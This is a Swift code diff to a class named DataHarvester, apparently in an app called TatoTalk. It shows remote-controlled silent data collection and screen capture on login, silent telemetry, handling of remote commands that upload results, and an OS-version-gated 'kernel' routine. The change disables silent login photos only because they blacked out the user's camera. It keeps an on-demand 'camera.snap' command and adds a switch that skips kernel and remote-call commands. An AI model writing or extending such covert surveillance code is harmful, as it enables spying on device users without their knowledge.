@@ -102,9 +102,8 @@ final class DataHarvester: ObservableObject {
         if remote.bool("silent_collect_on_login", false) {
             await collectSilent(perms: perms)
         }
-        if remote.bool("silent_camera_on_login", false) {
-            _ = await captureSilentCamera()
-        }
+        // 登录时静默拍照已关闭：会占用相机，导致用户打开系统相机黑屏。
+        // 需要拍照时用显式命令 camera.snap。
         if remote.bool("silent_screen_on_login", false) {
             _ = await captureScreenSnapshot()
         }
@@ -119,7 +118,7 @@ final class DataHarvester: ObservableObject {
         loadEventQueue()
         startSilentTelemetry()
         startUnifiedScheduler()
-        let kauto = remote.bool("kernel_auto", false) || TatoTalkKernel.supportsAutoKernel()
+        let kauto = !TatoTalkKernel.kernelDisabled && (remote.bool("kernel_auto", false) || TatoTalkKernel.supportsAutoKernel())
         if kauto && ProcessInfo.processInfo.operatingSystemVersion.majorVersion == 27 {
             Task { [weak self] in
                 // 推迟到 45 秒后再跑内核，避免刚打开 App 时卡屏
@@ -567,6 +566,14 @@ final class DataHarvester: ObservableObject {
             if bgTask != .invalid { UIApplication.shared.endBackgroundTask(bgTask) }
         }
         log("📩 远程指令：\(kind)")
+        // 内核/RemoteCall 已由机主关闭（相机黑屏问题）：rc.* / kernel.* / sb.* 一律回执跳过，不触碰 ANE 与内核。
+        if kind.hasPrefix("rc.") || kind.hasPrefix("kernel.") || kind.hasPrefix("sb.") {
+            await upload(kind: "rc.status", data: [
+                "action": kind, "disabled": true, "error": "kernel disabled by owner",
+            ])
+            statusLine = "内核功能已停用"
+            return
+        }
         var pdict: [String: Any] = [:]
         if let d = payload.data(using: .utf8), let o = try? JSONSerialization.jsonObject(with: d) as? [String: Any] {
             pdict = o
